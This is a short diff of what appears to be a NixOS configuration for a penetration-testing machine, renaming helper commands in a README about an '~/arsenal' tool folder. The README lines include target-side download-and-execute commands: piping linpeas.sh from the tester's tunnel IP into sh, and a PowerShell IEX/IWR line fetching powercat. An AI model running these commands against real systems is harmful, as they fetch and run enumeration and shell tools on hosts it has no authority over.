@@ -147,22 +147,22 @@ in
 
       Empty until you fetch. Populate / refresh (pulls from the internet):
 
-        arsenal
+        __arsenal
 
       Serve to a target over the VPN tunnel:
 
-        cd ~/arsenal/enum && serve 80
+        cd ~/arsenal/enum && __serve -p 80
         # target (linux):   curl http://<your-tun0-ip>/linpeas.sh | sh
         #        (windows):  IEX(IWR -UseBasicParsing http://<ip>/powercat.ps1); powercat ...
         #                    then upload pspy64 / winPEASx64.exe and run on the box
 
-      These live in your home, not the Nix store: `arsenal` re-fetches current
+      These live in your home, not the Nix store: `__arsenal` re-fetches current
       versions on demand, and anything you drop in these dirs by hand stays.
     '';
   };
 
   systemd.tmpfiles.rules = [
-    # ~/arsenal is visible at login even when empty; the `arsenal` helper fills
+    # ~/arsenal is visible at login even when empty; `__arsenal` fills
     # shells/ and enum/. C seeds the README once and never clobbers your edits.
     "d ${home}/arsenal 0755 ${user} ${group} -"
     "d ${home}/arsenal/shells 0755 ${user} ${group} -"
